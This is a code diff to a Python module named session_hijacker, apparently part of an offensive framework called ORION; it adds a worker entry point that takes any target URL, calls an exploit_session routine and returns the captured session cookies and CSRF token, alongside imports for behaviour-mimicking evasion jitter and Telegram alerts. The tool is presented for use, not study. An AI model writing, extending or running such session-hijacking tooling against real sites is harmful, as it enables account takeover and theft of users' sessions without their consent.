@@ -16,6 +16,7 @@ import time
 import hmac
 import hashlib
 import base64
+from typing import Any
 from bs4 import BeautifulSoup
 from urllib.parse import urlsplit
 
@@ -25,8 +26,9 @@ from modules.telemetry import stream_proof
 from modules.telegram_notifier import send_telegram_alert
 from modules.behavioral_mimic import apply_behavioral_jitter, get_randomized_hints
 
-# Suppress insecure HTTPS warnings if self-signed certs are used in pre-production
-httpx._config.DEFAULT_CIPHERS += ":HIGH:!MEDIUM:!LOW:!NULL"
+# Guard cipher override for httpx versions that no longer expose _config.DEFAULT_CIPHERS
+if hasattr(httpx, "_config") and hasattr(httpx._config, "DEFAULT_CIPHERS"):
+    httpx._config.DEFAULT_CIPHERS += ":HIGH:!MEDIUM:!LOW:!NULL"
 
 # Keywords required to pass the zero-noise filter
 HIGH_VALUE_KEYWORDS = [
@@ -292,6 +294,29 @@ def exploit_session(target_url):
         else:
             print("[-] Warning: Handshake completed but no session cookies or tokens were issued.")
             return None, None
+
+
+def run(input_data: dict[str, Any]) -> dict[str, Any]:
+    """ORION worker entry point for session_hijacker."""
+    payload = input_data if isinstance(input_data, dict) else {}
+    target = str(payload.get("target") or payload.get("target_url") or payload.get("url") or "").strip()
+
+    if not target:
+        return {
+            "status": "skipped",
+            "module": "session_hijacker",
+            "reason": "No 'target' or 'target_url' provided in input_data.",
+        }
+
+    session_data, csrf_token = exploit_session(target)
+    return {
+        "status": "completed",
+        "module": "session_hijacker",
+        "target": target,
+        "csrf_token": csrf_token,
+        "session": session_data,
+    }
+
 
 if __name__ == "__main__":
     target = sys.argv[1] if len(sys.argv) > 1 else None
